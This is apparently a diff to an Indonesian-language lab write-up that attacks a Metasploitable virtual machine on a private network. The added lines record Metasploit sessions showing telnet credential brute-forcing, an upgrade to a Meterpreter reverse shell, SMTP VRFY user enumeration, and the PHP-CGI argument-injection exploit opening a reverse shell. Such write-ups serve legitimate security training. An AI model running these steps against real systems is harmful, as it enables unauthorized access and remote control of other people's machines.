@@ -104,6 +104,8 @@ _[*] Auxiliary module execution completed_
 
 ### Exploitasi Port 23 - TELNET
 
+**Credential Capture by Wireshark**
+
 _telnet 192.168.100.39_
 
 _Trying 192.168.100.39..._
@@ -144,6 +146,144 @@ _No mail._
 _msfadmin@metasploitable:~$ whoami_
 
 _msfadmin_
+
+**Menggunakan exploit dari metasploit auxiliary/scanner/telnet/telnet_login**
+
+_[msf](Jobs:0 Agents:0) >> use auxiliary/scanner/telnet/telnet_login_
+
+_[msf](Jobs:0 Agents:0) auxiliary(scanner/telnet/telnet_login) >> set rhosts 192.168.100.39_
+
+_[msf](Jobs:0 Agents:0) auxiliary(scanner/telnet/telnet_login) >> set user_file user.txt_
+
+_[msf](Jobs:0 Agents:0) auxiliary(scanner/telnet/telnet_login) >> set pass_file pass.txt_
+
+_[msf](Jobs:0 Agents:0) auxiliary(scanner/telnet/telnet_login) >> set stop_on_success true_
+
+
+_[msf](Jobs:0 Agents:0) auxiliary(scanner/telnet/telnet_login) >> run_
+
+_[!] 192.168.100.39:23     - No active DB -- Credential data will not be saved!_
+
+_[+] 192.168.100.39:23     - 192.168.100.39:23 - Login Successful: msfadmin:msfadmin_
+
+_[*] 192.168.100.39:23     - Attempting to start session 192.168.100.39:23 with msfadmin:msfadmin_
+
+_[*] Command shell session 1 opened (192.168.100.36:35973 -> 192.168.100.39:23) at 2024-09-08 13:56:08 +0000_
+
+_[*] 192.168.100.39:23     - Scanned 1 of 1 hosts (100% complete)_
+
+_[*] Auxiliary module execution completed_
+
+_[msf](Jobs:0 Agents:3) auxiliary(scanner/telnet/telnet_login) >> sessions -u 1_
+
+_[*] Executing 'post/multi/manage/shell_to_meterpreter' on session(s): [1]_
+
+_[!] SESSION may not be compatible with this module:_
+
+_[!]  * incompatible session platform:_
+
+_[*] Upgrading session ID: 1_
+
+_[*] Starting exploit/multi/handler_
+
+_[*] Started reverse TCP handler on 192.168.100.36:4433_
+
+_[*] Sending stage (1017704 bytes) to 192.168.100.39_
+
+_[*] Meterpreter session 4 opened (192.168.100.36:4433 -> 192.168.100.39:44848) at 2024-09-08 13:58:01 +0000_
+
+_[*] Command stager progress: 100.00% (773/773 bytes)_
+
+_[msf](Jobs:0 Agents:4) auxiliary(scanner/telnet/telnet_login) >> sessions 2_
+
+_[*] Starting interaction with 2..._
+
+_msfadmin@metasploitable:~$ whoami_
+
+_msfadmin_
+
+_msfadmin@metasploitable:~$ uname -a_
+
+_Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686 GNU/Linux_
+
+***
+
+### Exploitasi Port 25 - SMTP
+
+**User Enumeration**
+
+_smtp-user-enum -M VRFY -U user.txt -t 192.168.100.39_
+
+_Starting smtp-user-enum v1.2 ( http://pentestmonkey.net/tools/smtp-user-enum )_
+
+ _----------------------------------------------------------_
+
+_|                   Scan Information                       |_
+
+ _----------------------------------------------------------_
+
+
+_Mode ..................... VRFY_
+
+_Worker Processes ......... 5_
+
+_Usernames file ........... user.txt_
+
+_Target count ............. 1_
+
+_Username count ........... 4_
+
+_Target TCP port .......... 25_
+
+_Query timeout ............ 5 secs_
+
+_Target domain ............_
+
+_######## Scan started at Sun Sep  8 14:06:25 2024 #########_
+
+_192.168.100.39: postgres exists_
+
+_192.168.100.39: msfadmin exists_
+
+_192.168.100.39: user exists_
+
+_192.168.100.39: service exists_
+
+_######## Scan completed at Sun Sep  8 14:06:26 2024 #########_
+
+_4 results._
+
+_4 queries in 1 seconds (4.0 queries / sec)_
+
+***
+
+### Exploitasi Port 80 - PHP_CGI
+
+**Menggunakan exploit dari metasploit exploit/multi/http/php_cgi_arg_injection**
+
+**192.168.100.39/phpinfo.php**
+
+_[msf](Jobs:0 Agents:3) auxiliary(scanner/telnet/telnet_login) >> use exploit/multi/http/php_cgi_arg_injection_
+
+_[*] No payload configured, defaulting to php/meterpreter/reverse_tcp_
+
+_[msf](Jobs:0 Agents:3) exploit(multi/http/php_cgi_arg_injection) >> set rhosts 192.168.100.39_
+
+_[msf](Jobs:0 Agents:3) exploit(multi/http/php_cgi_arg_injection) >> run_
+
+_[*] Started reverse TCP handler on 192.168.100.36:4444_
+
+_[*] Sending stage (39927 bytes) to 192.168.100.39_
+
+_[*] Meterpreter session 5 opened (192.168.100.36:4444 -> 192.168.100.39:60097) at 2024-09-08 14:13:55 +0000_
+
+_(Meterpreter 5)(/var/www) > sysinfo_
+
+_Computer    : metasploitable_
+
+_OS          : Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686_
+
+_Meterpreter : php/linux_
 
 ***
 
